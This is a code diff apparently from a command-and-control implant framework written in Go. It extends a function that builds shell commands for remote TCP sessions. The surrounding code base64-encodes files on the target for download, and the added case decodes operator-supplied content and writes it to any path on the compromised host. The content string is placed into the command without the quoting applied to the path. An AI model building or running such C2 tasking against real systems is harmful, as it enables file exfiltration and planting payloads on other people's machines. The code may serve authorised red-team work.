@@ -369,6 +369,15 @@ func buildTCPCommand(t TaskType, payload map[string]interface{}) (string, bool) 
 			`f=%s; if [ ! -e "$f" ]; then echo 'C2_DOWNLOAD_ERR: no such file or directory' >&2; exit 1; elif [ -d "$f" ]; then echo 'C2_DOWNLOAD_ERR: is a directory' >&2; exit 1; elif [ ! -r "$f" ]; then echo 'C2_DOWNLOAD_ERR: permission denied' >&2; exit 1; else base64 "$f" 2>/dev/null || base64 < "$f"; fi`,
 			q,
 		), true
+	case TaskTypeUpload:
+		// content rides the payload as base64 (capped at enqueue time); the
+		// synthesized command decodes it into place. No output comes back.
+		path, _ := payload["remote_path"].(string)
+		content, _ := payload["content_b64"].(string)
+		if strings.TrimSpace(path) == "" || strings.TrimSpace(content) == "" {
+			return "", false
+		}
+		return fmt.Sprintf("printf %%s '%s'|base64 -d > %s", content, shellQuote(path)), true
 	case TaskTypeExit:
 		return "exit 0", true
 	}
